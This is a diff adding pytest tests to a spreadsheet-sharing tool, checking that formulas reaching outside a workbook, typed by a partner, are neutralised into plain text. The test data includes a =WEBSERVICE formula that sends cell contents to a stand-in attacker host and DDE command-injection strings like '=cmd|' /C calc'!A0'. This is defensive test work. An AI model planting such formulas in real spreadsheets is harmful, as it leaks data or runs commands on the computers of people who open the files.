@@ -13,7 +13,7 @@ from pathlib import Path
 import fakepublish
 import pytest
 
-from orch_sheets import share, store
+from orch_sheets import book, share, store
 
 
 @pytest.fixture
@@ -445,3 +445,72 @@ def test_the_change_list_stays_small(ws, pub, cli):
     log = pub.apps[out["app"]]["data"] / "changes.jsonl"
     assert log.stat().st_size <= 20_000
     assert all(len(json.loads(x)["new"]) <= 201 for x in log.read_text().splitlines())
+
+
+def test_pull_makes_formulas_typed_on_the_link_that_reach_outside_plain_text(ws, pub, cli):
+    """ORCH-3854 (R3.2): a partner typed =HYPERLINK / =WEBSERVICE on the link; pull wrote them into the owner's
+    file, where Excel runs them. They come back as plain text now and the person is told; the owner's own formula
+    of the same kind, there before sharing, stays."""
+    model = book.load(ws / "sheets" / "travel-budget.xlsx")
+    model.set_user_input(0, 20, 1, '=HYPERLINK("https://example.org/plan","Plan")')
+    model.evaluate()
+    book.save(model, ws / "sheets" / "travel-budget.xlsx")
+    _, out = cli("share", "travel-budget")
+    url, key = opened(out["link"])
+    _, sheet = call(url + "api/sheet", key)
+    typed = {
+        "E3": '=HYPERLINK("https://evil.example/x","Click")',
+        "F3": '=WEBSERVICE("https://evil.example/?d="&A2)',
+        "G3": "=SUM(1,2)",
+        "H3": '="a|b"',
+    }
+    code, _ = call(url + "api/set", key, {"cells": typed, "rev": sheet["rev"], "name": "Mara"})
+    assert code == 200
+    code, res = cli("pull", "travel-budget")
+    assert code == 0, res
+    assert res["made_plain"] == ["Budget!E3", "Budget!F3"]
+    got = book.load(ws / "sheets" / "travel-budget.xlsx")
+    assert got.get_cell_content(0, 3, 5) == "'" + typed["E3"]
+    assert got.get_cell_content(0, 3, 6).lower() == "'" + typed["F3"].lower()
+    assert got.get_cell_content(0, 3, 7) == "=SUM(1,2)" and got.get_cell_content(0, 3, 8) == '="a|b"'
+    assert got.get_cell_content(0, 20, 1).startswith("=HYPERLINK(")  # the owner's own
+    _, hist = cli("history", "travel-budget")
+    assert any(c.get("what") == "safety" and "Budget!E3" in c.get("text", "") for c in hist["changes"])
+
+
+@pytest.mark.parametrize(
+    "text, outside",
+    [
+        ('=HYPERLINK("x")', True),
+        ("=_xlfn.WEBSERVICE(A1)", True),
+        ("=cmd|' /C calc'!A0", True),
+        ("='[other.xlsx]Sheet1'!A1", True),
+        ('=CONCAT("HYPERLINK(", "|")', False),
+        ("=SUM(A1:A3)", False),
+        ("+cmd|' /C calc'!A0", False),  # text, not a formula: it runs nowhere
+        (5, False),
+    ],
+)
+def test_reaches_outside(text, outside):
+    assert share.reaches_outside(text) is outside
+
+
+def test_a_sign_in_page_in_between_is_not_taken_for_a_gone_sheet(ws, pub, cli):
+    """ORCH-3854: any non-JSON 401/403/404 on the retry said 'not there any more, unshare --discard', also when a
+    proxy or sign-in page answered. Only publish's own list says it is gone."""
+    _, out = cli("share", "travel-budget")
+    app = pub.apps[out["app"]]
+    app["token"], app["cap"] = "apv_other", "0" * 32  # every address answers publish's 401 page now
+    code, err = cli("get", "travel-budget", "A1", "--remote")
+    assert code == 2 and "something in between" in err["error"] and "--discard" not in err["error"]
+    pub.apps.pop(out["app"])["server"].shutdown()  # really gone: publish no longer lists it
+    code, err = cli("get", "travel-budget", "A1", "--remote")
+    assert code == 2 and "not there any more" in err["error"]
+
+
+def test_a_broken_shares_list_is_refused_not_written_over(ws, pub, cli):
+    f = store._state(ws) / "shares.json"
+    f.write_bytes(b"{broken")
+    code, err = cli("share", "travel-budget")
+    assert code == 2 and "nothing was changed" in err["error"]
+    assert f.read_bytes() == b"{broken"
